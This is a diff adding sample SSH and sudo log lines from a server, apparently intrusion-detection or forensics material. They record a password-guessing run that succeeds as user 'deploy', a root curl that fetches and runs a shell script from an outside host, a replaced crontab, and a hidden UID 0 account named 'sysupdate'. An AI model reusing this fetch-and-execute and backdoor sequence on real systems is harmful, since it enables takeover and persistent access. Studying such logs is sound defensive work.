@@ -1,0 +1,12 @@
+Dec 14 02:11:03 web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.45 port 51122 ssh2
+Dec 14 02:11:05 web01 sshd[2213]: Failed password for invalid user admin from 203.0.113.45 port 51130 ssh2
+Dec 14 02:11:07 web01 sshd[2215]: Failed password for root from 203.0.113.45 port 51138 ssh2
+Dec 14 02:11:09 web01 sshd[2217]: Failed password for root from 203.0.113.45 port 51144 ssh2
+Dec 14 02:11:12 web01 sshd[2219]: Failed password for deploy from 203.0.113.45 port 51150 ssh2
+Dec 14 02:11:15 web01 sshd[2221]: Accepted password for deploy from 203.0.113.45 port 51158 ssh2
+Dec 14 02:11:15 web01 sshd[2221]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec 14 02:12:40 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://198.51.100.7/x.sh -o /tmp/.x.sh
+Dec 14 02:12:44 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash /tmp/.x.sh
+Dec 14 02:13:02 web01 crontab[2290]: (root) REPLACE (root)
+Dec 14 02:13:10 web01 useradd[2301]: new user: name=sysupdate, UID=0, GID=0, home=/root, shell=/bin/bash
+Dec 14 02:14:55 web01 sshd[2221]: pam_unix(sshd:session): session closed for user deploy
